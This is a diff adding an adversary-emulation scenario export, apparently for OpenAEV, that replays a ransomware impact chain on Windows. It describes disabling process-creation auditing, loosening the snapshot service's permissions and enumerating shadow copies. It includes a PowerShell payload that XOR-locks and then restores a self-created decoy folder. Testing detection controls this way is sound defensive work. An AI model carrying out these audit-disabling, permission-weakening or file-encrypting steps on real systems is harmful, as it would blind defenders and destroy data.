@@ -1,0 +1,1673 @@
+{
+  "export_version": 1,
+  "scenario_articles": [],
+  "scenario_challenges": [],
+  "scenario_channels": [],
+  "scenario_documents": [],
+  "scenario_information": {
+    "scenario_category": "attack-scenario",
+    "scenario_default_kill_chain": null,
+    "scenario_dependencies": null,
+    "scenario_description": "Replays the post-compromise impact chain of a ransomware-as-a-service operation active since August 2026 with more than 70 claimed victims, including European luxury goods and food manufacturers in December 2026. Public research describes Rust builds for Windows and Linux that encrypt files and attack backups. The initial access vector is undisclosed, so the chain starts on an endpoint already under the operators' control.\n\nFour steps run on the endpoint, each requiring administrative rights.\n\n1. Records the setting of the Windows audit subcategory Detailed Tracking / Process Creation in a file under the temporary directory, then turns that subcategory off with auditpol; the cleanup re-applies the recorded setting and removes the file.\n\n2. Records the security descriptor of the service managing volume snapshots, rewrites it with a permissive descriptor granting full control to every account, then re-applies the recorded original and removes the state file.\n\n3. Enumerates the volume snapshots present with their identifier, volume and creation time, and reports the state and startup mode of the service managing them.\n\n4. Creates impact-decoy-t1486 under the temporary directory with five decoy text files and a marker file, transforms those five with a reversible XOR whose key is generated at run time and stored beside them, then reverses the transform and removes the folder; the cleanup repeats that reversal and removal.\n\nTechniques: audit impairment (T1562.002 style), T1490, T1486.\n\nTarget: an asset group of Windows endpoints with administrative rights.",
+    "scenario_documents": [],
+    "scenario_id": "660ef92b-1d7f-5ada-a830-6c8d67b004f6",
+    "scenario_lessons_anonymized": false,
+    "scenario_lessons_enabled": false,
+    "scenario_mail_from": "simulation@example.org",
+    "scenario_main_focus": "endpoint-protection",
+    "scenario_message_footer": null,
+    "scenario_message_header": null,
+    "scenario_name": "Ransomware Impact Chain - Recovery Surface and Bounded Decoy Encryption (Windows)",
+    "scenario_severity": "critical",
+    "scenario_subtitle": "Audit impairment, volume snapshot service surface and reversible transformation of a throwaway decoy folder",
+    "scenario_tags": [
+      "1cdd67e3-1816-5b1e-bb08-d74e5b808a75",
+      "46a1ea75-50c1-59a8-be03-a98ca080bdb6",
+      "cb10f9bf-494f-569b-9178-00d0c7147e5d",
+      "531da9b4-27d8-5275-bbc0-5ee30bd113a9",
+      "3be0d727-4189-588c-9f58-7311f4ab8f94",
+      "216c6d6b-f579-558f-9dba-14d549079a6d",
+      "5eb2ac48-0a0e-53b2-8a34-a1b8f281a08a",
+      "1ba63359-a954-5dec-b10a-89f1903167ce"
+    ]
+  },
+  "scenario_injects": [
+    {
+      "inject_all_teams": false,
+      "inject_city": null,
+      "inject_content": {
+        "expectations": [
+          {
+            "expectation_description": "A security control reports the rapid rewriting and renaming of a set of files with a new extension and the writing of an operator message.",
+            "expectation_name": "Bounded file transformation detected",
+            "expectation_score": 100,
+            "expectation_type": "DETECTION"
+          },
+          {
+            "expectation_description": "A security control blocks the rapid rewriting and renaming of a set of files with a new extension.",
+            "expectation_name": "Bounded file transformation prevented",
+            "expectation_score": 100,
+            "expectation_type": "PREVENTION"
+          }
+        ],
+        "obfuscator": "plain-text"
+      },
+      "inject_country": null,
+      "inject_depends_duration": 180,
+      "inject_depends_on": [],
+      "inject_description": "Creates the folder impact-decoy-t1486 under the temporary directory, writes five decoy text files and a marker file standing in for an operator message, generates a 16-byte key at run time and stores it beside them in decoy-transform-key.hex, then transforms those five files with a reversible XOR under a .locked-sim extension. The same step reverses the transform with that key and removes the folder; the cleanup repeats the reversal and removal.",
+      "inject_documents": [],
+      "inject_enabled": true,
+      "inject_id": "0a548f75-48f0-583b-bee8-70b38734f026",
+      "inject_injector_contract": {
+        "convertedContent": {
+          "config": {
+            "color_dark": "#000000",
+            "color_light": "#000000",
+            "label": {
+              "en": "OpenAEV Implant",
+              "fr": "OpenAEV Implant"
+            },
+            "type": "openaev_implant"
+          },
+          "context": {},
+          "contract_attack_patterns_external_ids": [],
+          "contract_id": "24205045-905f-5c15-ba18-889299015f89",
+          "domains": [
+            {
+              "domain_color": "#389CFF",
+              "domain_id": "ab6ca52b-c631-536f-85e2-dce8d960f3c4",
+              "domain_name": "Endpoint"
+            }
+          ],
+          "fields": [
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "assets",
+              "label": "Source assets",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "asset_groups",
+              "label": "Source asset groups",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset-group",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "1",
+              "choices": [
+                {
+                  "label": "plain-text",
+                  "value": "plain-text"
+                },
+                {
+                  "label": "base64",
+                  "value": "base64"
+                }
+              ],
+              "defaultValue": [
+                "plain-text"
+              ],
+              "key": "obfuscator",
+              "label": "Obfuscators",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "choice",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "availableExpectations": [
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [
+                    "EDR",
+                    "SIEM",
+                    "XDR"
+                  ],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Detection",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "DETECTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [
+                    "EDR",
+                    "XDR"
+                  ],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Prevention",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "PREVENTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Logging",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "LOGGING"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Not vulnerable",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "VULNERABILITY"
+                }
+              ],
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "expectations",
+              "label": "Expectations",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "expectation",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            }
+          ],
+          "is_atomic_testing": true,
+          "label": {
+            "en": "Reversible transform of a throwaway decoy folder",
+            "fr": "Reversible transform of a throwaway decoy folder"
+          },
+          "manual": false,
+          "needs_executor": true,
+          "outputs": [],
+          "platforms": [
+            "Windows"
+          ],
+          "variables": [
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.id",
+                  "label": "Id of the user in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.email",
+                  "label": "Email of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.firstname",
+                  "label": "First name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lastname",
+                  "label": "Last name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lang",
+                  "label": "Language of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.pgpKey",
+                  "label": "PGP key of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.phone",
+                  "label": "Phone number of the user",
+                  "type": "String"
+                }
+              ],
+              "key": "user",
+              "label": "User that will receive the injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.id",
+                  "label": "Id of the simulation in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.name",
+                  "label": "Name of the simulation",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.description",
+                  "label": "Description of the simulation",
+                  "type": "String"
+                }
+              ],
+              "key": "exercise",
+              "label": "Exercise of the current injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "n",
+              "children": [],
+              "key": "teams",
+              "label": "List of team names for the injection",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "player_uri",
+              "label": "Player interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "challenges_uri",
+              "label": "Challenges interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "scoreboard_uri",
+              "label": "Scoreboard interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "lessons_uri",
+              "label": "Lessons learned interface platform link",
+              "type": "String"
+            }
+          ]
+        },
+        "injector_contract_arch": "ALL_ARCHITECTURES",
+        "injector_contract_atomic_testing": true,
+        "injector_contract_attack_patterns": [
+          {
+            "attack_pattern_description": null,
+            "attack_pattern_external_id": "T1486",
+            "attack_pattern_id": "a28c46c3-7480-56f9-b864-585a9f0c1dfa",
+            "attack_pattern_kill_chain_phases": [],
+            "attack_pattern_name": "Data Encrypted for Impact"
+          }
+        ],
+        "injector_contract_content": "{\"config\":{\"color_dark\":\"#000000\",\"color_light\":\"#000000\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"type\":\"openaev_implant\"},\"context\":{},\"contract_attack_patterns_external_ids\":[],\"contract_id\":\"24205045-905f-5c15-ba18-889299015f89\",\"domains\":[{\"domain_color\":\"#389CFF\",\"domain_id\":\"ab6ca52b-c631-536f-85e2-dce8d960f3c4\",\"domain_name\":\"Endpoint\"}],\"fields\":[{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"assets\",\"label\":\"Source assets\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset-group\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"1\",\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"},{\"label\":\"base64\",\"value\":\"base64\"}],\"defaultValue\":[\"plain-text\"],\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"choice\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"availableExpectations\":[{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[\"EDR\",\"SIEM\",\"XDR\"],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Detection\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"DETECTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[\"EDR\",\"XDR\"],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Prevention\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"PREVENTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Logging\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"LOGGING\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Not vulnerable\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"VULNERABILITY\"}],\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"expectations\",\"label\":\"Expectations\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"expectation\",\"visibleConditionFields\":null,\"visibleConditionValues\":null}],\"is_atomic_testing\":true,\"label\":{\"en\":\"Reversible transform of a throwaway decoy folder\",\"fr\":\"Reversible transform of a throwaway decoy folder\"},\"manual\":false,\"needs_executor\":true,\"outputs\":[],\"platforms\":[\"Windows\"],\"variables\":[{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.pgpKey\",\"label\":\"PGP key of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.phone\",\"label\":\"Phone number of the user\",\"type\":\"String\"}],\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"Object\"},{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.id\",\"label\":\"Id of the simulation in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.name\",\"label\":\"Name of the simulation\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.description\",\"label\":\"Description of the simulation\",\"type\":\"String\"}],\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\"},{\"cardinality\":\"n\",\"children\":[],\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\"}]}",
+        "injector_contract_custom": false,
+        "injector_contract_domains": [
+          "ab6ca52b-c631-536f-85e2-dce8d960f3c4"
+        ],
+        "injector_contract_execution_threshold_minutes": null,
+        "injector_contract_external_id": null,
+        "injector_contract_id": "24205045-905f-5c15-ba18-889299015f89",
+        "injector_contract_import_available": false,
+        "injector_contract_injector_type": "openaev_implant",
+        "injector_contract_labels": {
+          "en": "Reversible transform of a throwaway decoy folder",
+          "fr": "Reversible transform of a throwaway decoy folder"
+        },
+        "injector_contract_manual": false,
+        "injector_contract_needs_executor": true,
+        "injector_contract_payload": {
+          "command_content": "$ErrorActionPreference='Continue'\n$d = Join-Path $env:TEMP 'impact-decoy-t1486'\nif (Test-Path -LiteralPath $d) { Remove-Item -LiteralPath $d -Recurse -Force -ErrorAction SilentlyContinue }\nNew-Item -ItemType Directory -Path $d -Force | Out-Null\n$key = New-Object byte[] 16\n$rng = [System.Security.Cryptography.RandomNumberGenerator]::Create()\n$rng.GetBytes($key)\n$rng.Dispose()\n$hex = ($key | ForEach-Object { $_.ToString('X2') }) -join ''\nSet-Content -LiteralPath (Join-Path $d 'decoy-transform-key.hex') -Value $hex -Encoding ASCII\n$original = @{}\n$n = 0\nforeach ($i in 1..5) {\n  $src = Join-Path $d ('decoy-' + $i + '.txt')\n  $text = 'decoy record ' + $i + ' written by this step for bounded impact emulation'\n  Set-Content -LiteralPath $src -Value $text -Encoding ASCII\n  $bytes = [System.IO.File]::ReadAllBytes($src)\n  $original[$src] = $bytes.Clone()\n  for ($j = 0; $j -lt $bytes.Length; $j++) { $bytes[$j] = $bytes[$j] -bxor $key[$j % $key.Length] }\n  [System.IO.File]::WriteAllBytes(($src + '.locked-sim'), $bytes)\n  Remove-Item -LiteralPath $src -Force -ErrorAction SilentlyContinue\n  $n++\n}\nSet-Content -LiteralPath (Join-Path $d 'RECOVERY-INFO.txt') -Value @('Simulation marker written by an adversary emulation step, standing in for an operator message.','Only the files this step created inside this folder were transformed.','The reversal key is stored beside them in decoy-transform-key.hex.') -Encoding ASCII\nWrite-Output ('[+] bounded decoy transform folder=' + $d + ' files_transformed=' + $n)\n$restored = 0\nforeach ($f in @(Get-ChildItem -LiteralPath $d -Filter '*.locked-sim' -File -ErrorAction SilentlyContinue)) {\n  $b = [System.IO.File]::ReadAllBytes($f.FullName)\n  for ($j = 0; $j -lt $b.Length; $j++) { $b[$j] = $b[$j] -bxor $key[$j % $key.Length] }\n  $plain = ($f.FullName -replace '\\.locked-sim$','')\n  [System.IO.File]::WriteAllBytes($plain, $b)\n  Remove-Item -LiteralPath $f.FullName -Force -ErrorAction SilentlyContinue\n  if (Test-Path -LiteralPath $plain) { $restored = $restored + 1 }\n}\nWrite-Output ('[*] files restored from the stored key: ' + $restored)\nRemove-Item -LiteralPath $d -Recurse -Force -ErrorAction SilentlyContinue\n$res = 0\nif (Test-Path -LiteralPath $d) { $res = 1 }\nWrite-Output ('[*] residual artifacts: ' + $res)\nif ($res -eq 0) { Write-Output '[*] restored=yes'; exit 0 }\nWrite-Output ('[!] restored=no: the decoy folder is still present at ' + $d)\nexit 3",
+          "command_executor": "psh",
+          "payload_arguments": [],
+          "payload_cleanup_command": "$ErrorActionPreference='SilentlyContinue'\n$d = Join-Path $env:TEMP 'impact-decoy-t1486'\n$res = 0\nif (Test-Path -LiteralPath $d) {\n  $kf = Join-Path $d 'decoy-transform-key.hex'\n  if (Test-Path -LiteralPath $kf) {\n    $hex = (Get-Content -LiteralPath $kf -Raw)\n    if ($hex) { $hex = $hex.Trim() }\n    if ($hex -and $hex.Length -ge 2) {\n      $key = New-Object byte[] ($hex.Length / 2)\n      for ($k = 0; $k -lt $key.Length; $k++) { $key[$k] = [Convert]::ToByte($hex.Substring($k * 2, 2), 16) }\n      foreach ($f in @(Get-ChildItem -LiteralPath $d -Filter '*.locked-sim' -File -ErrorAction SilentlyContinue)) {\n        $b = [System.IO.File]::ReadAllBytes($f.FullName)\n        for ($j = 0; $j -lt $b.Length; $j++) { $b[$j] = $b[$j] -bxor $key[$j % $key.Length] }\n        [System.IO.File]::WriteAllBytes(($f.FullName -replace '\\.locked-sim$', ''), $b)\n        Remove-Item -LiteralPath $f.FullName -Force -ErrorAction SilentlyContinue\n      }\n    }\n  }\n  Remove-Item -LiteralPath $d -Recurse -Force -ErrorAction SilentlyContinue\n}\nif (Test-Path -LiteralPath $d) { $res = 1 }\nWrite-Output ('[*] T1486 bounded decoy cleanup complete, residual artifacts: ' + $res)\nexit 0",
+          "payload_cleanup_executor": "psh",
+          "payload_description": "Data Encrypted for Impact emulation (ATT&CK T1486), bounded to a throwaway decoy folder the step creates itself. It makes the folder impact-decoy-t1486 in the temporary folder, writes five small text files with known content and a plain-text marker file standing in for an operator message, then transforms only those five files with a reversible XOR using a 16-byte key generated at run time, writes each result under a .locked-sim extension and stores the key beside them in decoy-transform-key.hex. The same step then reverses the transformation with that key, removes the folder recursively, prints the number of files transformed and restored and the residual artifact count, and exits 3 if the folder is still present. The cleanup repeats the reversal from the stored key and the removal of the folder, reports the residual artifact count and exits 0 when the folder is already absent or the step was blocked by a control.",
+          "payload_detection_remediations": [],
+          "payload_elevation_required": false,
+          "payload_execution_arch": "ALL_ARCHITECTURES",
+          "payload_expectations": [
+            "DETECTION",
+            "PREVENTION"
+          ],
+          "payload_expected_security_platforms": {
+            "DETECTION": [
+              "EDR",
+              "XDR",
+              "SIEM"
+            ],
+            "PREVENTION": [
+              "EDR",
+              "XDR"
+            ]
+          },
+          "payload_external_id": "4c64b5a9-8754-5048-bd0f-40b724f06b88",
+          "payload_id": "5096fa3c-65bf-54ee-896a-244291970552",
+          "payload_name": "Reversible transform of a throwaway decoy folder",
+          "payload_output_parsers": [],
+          "payload_platforms": [
+            "Windows"
+          ],
+          "payload_prerequisites": [],
+          "payload_source": "MANUAL",
+          "payload_status": "UNVERIFIED",
+          "payload_type": "Command"
+        },
+        "injector_contract_payload_status": "UNVERIFIED",
+        "injector_contract_platforms": [
+          "Windows"
+        ],
+        "injector_contract_providing": [],
+        "injector_contract_tags": [
+          "6acb62ca-9c97-5829-86d7-5a7c68acee18"
+        ],
+        "injector_contract_vulnerabilities": []
+      },
+      "inject_tags": [],
+      "inject_teams": [],
+      "inject_title": "4. Transform and restore a throwaway decoy folder"
+    },
+    {
+      "inject_all_teams": false,
+      "inject_city": null,
+      "inject_content": {
+        "expectations": [
+          {
+            "expectation_description": "A security control reports the enumeration of the volume shadow copies and the query of the service that manages them.",
+            "expectation_name": "Recovery surface enumeration detected",
+            "expectation_score": 100,
+            "expectation_type": "DETECTION"
+          },
+          {
+            "expectation_description": "A security control blocks the enumeration of the volume shadow copies and the query of the service that manages them.",
+            "expectation_name": "Recovery surface enumeration prevented",
+            "expectation_score": 100,
+            "expectation_type": "PREVENTION"
+          }
+        ],
+        "obfuscator": "plain-text"
+      },
+      "inject_country": null,
+      "inject_depends_duration": 120,
+      "inject_depends_on": [],
+      "inject_description": "Enumerates the volume snapshots present on the host and prints each snapshot identifier, its volume and its creation time, then reports the state and startup mode of the service that manages them. This is the recovery-surface reconnaissance operators perform before an encryption stage. An empty inventory is a valid result.",
+      "inject_documents": [],
+      "inject_enabled": true,
+      "inject_id": "985f881d-cd7f-5298-85a7-ccb8dd26dc53",
+      "inject_injector_contract": {
+        "convertedContent": {
+          "config": {
+            "color_dark": "#000000",
+            "color_light": "#000000",
+            "label": {
+              "en": "OpenAEV Implant",
+              "fr": "OpenAEV Implant"
+            },
+            "type": "openaev_implant"
+          },
+          "context": {},
+          "contract_attack_patterns_external_ids": [],
+          "contract_id": "bb78432f-b45f-5775-848a-4f33e82f212b",
+          "domains": [
+            {
+              "domain_color": "#389CFF",
+              "domain_id": "ab6ca52b-c631-536f-85e2-dce8d960f3c4",
+              "domain_name": "Endpoint"
+            }
+          ],
+          "fields": [
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "assets",
+              "label": "Source assets",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "asset_groups",
+              "label": "Source asset groups",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset-group",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "1",
+              "choices": [
+                {
+                  "label": "plain-text",
+                  "value": "plain-text"
+                },
+                {
+                  "label": "base64",
+                  "value": "base64"
+                }
+              ],
+              "defaultValue": [
+                "plain-text"
+              ],
+              "key": "obfuscator",
+              "label": "Obfuscators",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "choice",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "availableExpectations": [
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Logging",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "LOGGING"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Not vulnerable",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "VULNERABILITY"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Detection",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "DETECTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Prevention",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "PREVENTION"
+                }
+              ],
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "expectations",
+              "label": "Expectations",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "expectation",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            }
+          ],
+          "is_atomic_testing": true,
+          "label": {
+            "en": "Volume snapshot inventory and recovery service state",
+            "fr": "Volume snapshot inventory and recovery service state"
+          },
+          "manual": false,
+          "needs_executor": true,
+          "outputs": [],
+          "platforms": [
+            "Windows"
+          ],
+          "variables": [
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.id",
+                  "label": "Id of the user in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.email",
+                  "label": "Email of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.firstname",
+                  "label": "First name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lastname",
+                  "label": "Last name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lang",
+                  "label": "Language of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.pgpKey",
+                  "label": "PGP key of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.phone",
+                  "label": "Phone number of the user",
+                  "type": "String"
+                }
+              ],
+              "key": "user",
+              "label": "User that will receive the injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.id",
+                  "label": "Id of the simulation in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.name",
+                  "label": "Name of the simulation",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.description",
+                  "label": "Description of the simulation",
+                  "type": "String"
+                }
+              ],
+              "key": "exercise",
+              "label": "Exercise of the current injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "n",
+              "children": [],
+              "key": "teams",
+              "label": "List of team names for the injection",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "player_uri",
